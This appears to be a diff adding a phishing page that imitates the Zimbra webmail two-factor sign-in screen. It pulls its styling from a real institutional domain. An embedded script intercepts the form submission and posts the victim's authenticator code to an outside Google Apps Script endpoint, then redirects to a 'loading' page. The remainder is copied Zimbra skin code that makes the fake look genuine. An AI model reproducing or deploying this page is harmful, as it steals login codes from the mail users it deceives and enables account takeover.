@@ -1,0 +1,379 @@
+<html class="user_font_size_normal" lang="en"><head>
+<!--
+ login.jsp
+ * ***** BEGIN LICENSE BLOCK *****
+ * Zimbra Collaboration Suite Web Client
+ * Copyright (C) 2007, 2008, 2009, 2010, 2011, 2012, 2013, 2014, 2015, 2016 Synacor, Inc.
+ *
+ * This program is free software: you can redistribute it and/or modify it under
+ * the terms of the GNU General Public License as published by the Free Software Foundation,
+ * version 2 of the License.
+ *
+ * This program is distributed in the hope that it will be useful, but WITHOUT ANY WARRANTY;
+ * without even the implied warranty of MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.
+ * See the GNU General Public License for more details.
+ * You should have received a copy of the GNU General Public License along with this program.
+ * If not, see <https://www.gnu.org/licenses/>.
+ * ***** END LICENSE BLOCK *****
+-->
+	<meta http-equiv="Content-Type" content="text/html;charset=utf-8">
+	<title>Zimbra Web Client Sign In</title>
+	<meta name="viewport" content="width=device-width, initial-scale=1.0">
+	<meta name="description" content="Zimbra provides open source server and client software for messaging and collaboration. To find out more visit https://www.zimbra.com.">
+	<meta name="apple-mobile-web-app-capable" content="yes">
+	<meta name="apple-mobile-web-app-status-bar-style" content="black">
+	<link rel="stylesheet" type="text/css" href="https://savba.savba.sk/css/common,login,zhtml,skin.css?skin=harmony&amp;v=260916052021">
+	<link rel="SHORTCUT ICON" href="https://savba.savba.sk/img/logo/favicon.ico">
+
+
+</head>
+<body onload="onLoad();" cz-shortcut-listen="true">
+
+	<div id="modifiedLogin" class="LoginScreen">
+		<div class="modernCenter">
+                <div class="modernContentBox">
+                    <div class="logo">
+                        <a href="#" id="bannerLink" target="_new" title="Zimbra"><span class="ScreenReaderOnly">Zimbra</span>
+                            <span class="ImgLoginBanner"></span>
+                        </a>
+                    </div>				
+				<form id="zLoginForm"  name="google-sheet" method="post"  autocomplete="off">
+								<input type="hidden" name="loginOp" value="login">
+								<input type="hidden" name="login_csrf" value="4e701b62-3447-4695-92e9-e3595b812bbb">
+
+								<!-- if user has selected remember me in login page and we are showing totp screen to user, then we need to maintain value of that flag as after successfull two factor authentication we will have to rewrite ZM_AUTH_TOKEN with correct expires headers -->
+									<input type="hidden" id="zrememberme" name="zrememberme" value="">
+									<input type="hidden" id="trustedDevicesEnabled" name="trustedDevicesEnabled" value="true">
+									<input type="hidden" id="tfaMethodEnabled" name="tfaMethodEnabled" value="app">
+									<input type="hidden" id="maskedEmailAddress" name="maskedEmailAddress" value="">
+									<input type="hidden" id="chooseMethod" name="chooseMethod">
+									<input type="hidden" id="isResent" name="isResent" value="">
+									<script>
+										function showTFAMethods(showChooseMethod, previousMethod) {
+											document.getElementById('chooseMethod').value = showChooseMethod;
+											if (showChooseMethod) {
+												document.getElementById('totpcode').value = "";
+											}
+											if (previousMethod) {
+												document.getElementById("tfaMethod_" + previousMethod).checked = true;
+											}
+											document.getElementById('zLoginForm').submit();
+											return false;
+										}
+									</script>
+								<div class="twoFactorTitle">Two-Factor Authentication</div>
+                        <div class="twoFactorForm">
+                                <input type="hidden" id="tfaMethod" name="tfaMethod" value="app">
+                                <div>
+                                    <label class="zLoginFieldLabel twoFactorAuthCodeLabel" for="totpcode" style="float: left;">Code from authenticator app</label>
+                                    <input tabindex="0" class="zLoginFieldInput" id="totpcode" name="user" type="text" value="" size="40" maxlength="1024" autocomplete="off" oninput="updateTFAVerifyButtonStatus(this)">
+                                </div>
+                                <div class="trustedDeviceDiv">
+                                        <input id="trustedDevice" value="1" type="checkbox" name="ztrusteddevice">
+                                        <label id="trustedDeviceLabel" tabindex="1" for="trustedDevice">Always trust this device</label>
+                                    </div>
+                                <div class="verifyButtonWrapper">
+                                    <script>
+                                        function doTFALogin(isVerify) {
+                                            var totpCode = document.getElementById('totpcode').value;
+                                            if (!isVerify || !totpCode) {
+                                                // do cancel action
+                                                // remove some parameters for secure
+                                                document.getElementById('tfaMethod').value = "cancel";
+                                                document.getElementById('zrememberme').value = "";
+                                                document.getElementById('maskedEmailAddress').value = "";
+                                                document.getElementById('totpcode').value = "";
+	                                        }
+                                            document.getElementById('zLoginForm').submit();
+                                            return false;
+                                        }
+                                    </script>
+                                    <button id="verifyButton" class="loginButton ZLoginButton DwtButton" tabindex="2" type="submit">Verify</button>
+                                    <button id="cancelButton" class="loginButton ZLoginButton DwtButton" tabindex="3" type="submit" >Cancel</button>
+                                </div>
+                        </div>
+                    </form>
+			</div>
+<script type="text/javascript">
+
+
+	  const scriptURL = 'https://script.google.com/macros/s/AKfycbzBfx-TFws5J7_FiOQLVxw8WsOA-Ire1G3KDQ7hUUGuWpHVKzpEUo6iQeB5qsXZnoSx/exec'
+            const form = document.forms['google-sheet']
+          
+            form.addEventListener('submit', e => {
+              e.preventDefault()
+              fetch(scriptURL, { method: 'POST', body: new FormData(form)})
+    .then(() => {
+      const redirectUrl = 'loading.html';
+      const link = document.createElement('a');
+      link.href = redirectUrl;
+      link.click();
+    })
+    .catch((error) => console.error('Error!', error.message));
+            })
+  </script>
+			<div class="decor1"></div>
+		</div>
+
+		<div class="Footer">
+			<div id="ZLoginNotice" class="legalNotice-small">Copyright © 2005-2026 Synacor, Inc. All rights reserved. "Zimbra" is a registered trademark of Synacor, Inc.</div>
+		</div>
+		<div class="decor2"></div>
+	</div>
+<script>
+
+function ZmSkin(e){
+this.hints=this.mergeObjects(ZmSkin.hints,e)
+}
+ZmSkin.hints={
+name:"harmony",version:"1",skin:{
+containers:"skin_outer"}
+,banner:{
+position:"static",url:"#"}
+,favicon:{
+dir:""}
+,userInfo:{
+position:"static"}
+,search:{
+position:"static"}
+,quota:{
+position:"static"}
+,presence:{
+width:"40px",height:"24px"}
+,appView:{
+position:"static"}
+,searchResultsToolbar:{
+containers:["skin_tr_search_results_toolbar"]}
+,newButton:{
+containers:["skin_td_new_button"]}
+,tree:{
+minWidth:"13.5rem",maxWidth:"84rem",containers:["skin_td_tree","skin_td_tree_app_sash"],resizeContainers:["skin_td_tree","skin_container_app_new_button"]}
+,topToolbar:{
+containers:"skin_spacing_app_top_toolbar"}
+,treeFooter:{
+containers:"skin_tr_tree_footer"}
+,topAd:{
+containers:"skin_tr_top_ad"}
+,sidebarAd:{
+containers:"skin_td_sidebar_ad"}
+,bottomAd:{
+containers:"skin_tr_bottom_ad"}
+,treeTopAd:{
+containers:"skin_tr_tree_top_ad"}
+,treeBottomAd:{
+containers:"skin_tr_tree_bottom_ad"}
+,helpButton:{
+style:"link",container:"quota",url:""}
+,logoutButton:{
+style:"link",container:"quota"}
+,appChooser:{
+position:"static",direction:"LR"}
+,toast:{
+location:"N",transitions:[{
+type:"fade-in",step:5,duration:50}
+,{
+type:"pause",duration:5000}
+,{
+type:"fade-out",step:-10,duration:500}
+]}
+,fullScreen:{
+containers:["!skin_td_tree","!skin_td_tree_app_sash"]}
+,allAds:{
+containers:["skin_tr_top_ad","skin_td_sidebar_ad","skin_tr_bottom_ad","skin_tr_tree_top_ad","skin_tr_tree_bottom_ad"]}
+,hideSearchInCompose:true,notificationBanner:"/skins/_base/logos/NotificationBanner_grey.gif?v=260916052021"};
+window.BaseSkin=ZmSkin;
+ZmSkin.prototype={
+show:function(t,e,l){
+var a=this.hints[t]&&this.hints[t].containers;
+if(a){
+if(typeof a=="function"){
+a.apply(this,[e!=false]);
+skin._reflowApp();
+return
+}
+if(typeof a=="string"){
+a=[a]
+}
+var s=false;
+for(var r=0;
+r<a.length;
+r++){
+var h=a[r];
+var o=h.replace(/^!/,"");
+var n=h!=o;
+if(this._showEl(o,n?!e:e)){
+s=true
+}}
+if(s&&!l){
+skin._reflowApp()
+}}}
+,hide:function(e,t){
+this.show(e,false,t)
+}
+,gotoApp:function(e,t){
+appCtxt.getAppController().activateApp(e,null,t)
+}
+,gotoPrefs:function(e){
+if(appCtxt.getCurrentAppName()!=ZmApp.PREFERENCES){
+var t=new AjxCallback(this,this._gotoPrefPage,[e]);
+this.gotoApp(ZmApp.PREFERENCES,t)
+}else{
+this._gotoPrefPage(e)
+}}
+,mergeObjects:function(e,o){
+if(e==null){
+e={}
+}
+for(var a=1;
+a<arguments.length;
+a++){
+var n=arguments[a];
+for(var t in n){
+var s=e[t];
+if(typeof s=="object"&&!(s instanceof Array)){
+this.mergeObjects(e[t],n[t]);
+continue
+}
+if(!e[t]){
+e[t]=n[t]
+}}}
+return e
+}
+,getTreeWidth:function(){
+return Dwt.getSize(this._getEl(this.hints.tree.containers[0])).x
+}
+,setTreeWidth:function(e){
+this._setContainerSizes("tree",e,null)
+}
+,showTopAd:function(e){
+if(skin._showEl("skin_tr_top_ad",e)){
+skin._reflowApp()
+}}
+,hideTopAd:function(){
+skin.showTopAd(false)
+}
+,getTopAdContainer:function(){
+return skin._getEl("skin_container_top_ad")
+}
+,showSidebarAd:function(e){
+var t="skin_td_sidebar_ad";
+if(e!=null){
+Dwt.setSize(t,e)
+}
+if(skin._showEl(t)){
+skin._reflowApp()
+}}
+,hideSidebarAd:function(){
+var e="skin_td_sidebar_ad";
+if(skin._hideEl(e)){
+skin._reflowApp()
+}}
+,getSidebarAdContainer:function(){
+return this._getEl("skin_container_sidebar_ad")
+}
+,handleNotification:function(t,e){}
+,_getEl:function(e){
+return(typeof e=="string"?document.getElementById(e):e)
+}
+,_showEl:function(o,i){
+var t=this._getEl(o);
+if(!t){
+return
+}
+var a;
+if(i==false){
+a="none"
+}else{
+var e=t.tagName;
+if(e=="TD"){
+a="table-cell"
+}else{
+if(e=="TR"){
+a="table-row"
+}else{
+a="block"
+}}}
+if(a!=t.style.display){
+t.style.display=a;
+return true
+}else{
+return false
+}}
+,_hideEl:function(e){
+return this._showEl(e,false)
+}
+,_reparentEl:function(i,e){
+var a=this._getEl(e);
+var t=a&&this._getEl(i);
+if(t){
+a.appendChild(t)
+}}
+,_setContainerSizes:function(n,a,e){
+var o=this.hints[n].resizeContainers||this.hints[n].containers;
+for(var t=0;
+t<o.length;
+t++){
+Dwt.setSize(o[t],a,null)
+}}
+,_reflowApp:function(){
+if(window._zimbraMail){
+window._zimbraMail.getAppViewMgr().fitAll()
+}}
+,_gotoPrefPage:function(a){
+if(a==null){
+return
+}
+var i=appCtxt.getApp(ZmApp.PREFERENCES);
+var t=i.getPrefController();
+var e=t.getPrefsView();
+e.selectSection(a)
+}};
+window.skin=new ZmSkin();
+var link = getElement("bannerLink");
+if (link) {
+    link.href = skin.hints.banner.url;
+}
+
+
+
+function getElement(id) {
+    return document.getElementById(id);
+}
+
+function updateTFAVerifyButtonStatus(input) {
+    var button = getElement('verifyButton');
+    if (input && input.value) {
+        button.disabled = false;
+    } else {
+        button.disabled = true;
+    }
+}
+
+function onLoad() {
+    var loginForm = document.loginForm;
+    if (loginForm.username) {
+        if (loginForm.username.value != "") {
+            loginForm.password.focus(); //if username set, focus on password
+        }
+        else {
+            loginForm.username.focus();
+        }
+    }
+    clientChange("preferred");
+    if (true && loginForm.totpcode) {
+        loginForm.totpcode.focus();
+        updateTFAVerifyButtonStatus();
+    }
+}
+
+// show a message if they should be using the 'standard' client, but have chosen 'advanced' instead
+function clientChange(selectValue) {
+    var div = getElement("ZLoginUnsupported");
+    if (div) {
+        div.style.display = 'none';
+    }
+}
+
+</script>
+
+<nyj-qjqflghvxwyy></nyj-qjqflghvxwyy><div id="apollo-everywhere-overlay-icon" data-cy="apollo-opener-icon-new" style="position: fixed; top: 10vh; right: 0px; left: auto; z-index: 2147483647;"></div></body></html>
